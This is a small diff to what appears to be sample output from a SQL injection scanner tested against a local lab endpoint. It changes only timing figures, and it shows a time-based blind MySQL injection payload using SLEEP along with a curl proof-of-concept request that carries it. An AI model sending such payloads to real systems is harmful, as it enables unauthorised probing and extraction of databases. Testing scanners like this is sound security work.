@@ -6,7 +6,7 @@ $ sqlex -u 'http://127.0.0.1:8000/mysql/time?id=1' -t T -b --flush-session --thr
   Technique: time-based blind
   Title    : MySQL >= 5.0.12 time-based blind (query SLEEP)
   Payload  : (SELECT(0)FROM(SELECT(SLEEP(2)))a)
-  Evidence : baseline mean=0.01s stddev=0.00s max=0.01s threshold=1.51s; sleep(0) avg 0.01s, sleep(2) avg 2.01s, sleep(4) 4.02s — delay scales with the injected value
+  Evidence : baseline mean=0.01s stddev=0.00s max=0.01s threshold=1.51s; sleep(0) avg 0.02s, sleep(2) avg 2.02s, sleep(4) 4.02s — delay scales with the injected value
 
 [POC] curl -sS -k -i 'http://127.0.0.1:8000/mysql/time?id=%28SELECT%280%29FROM%28SELECT%28SLEEP%282%29%29%29a%29'
 
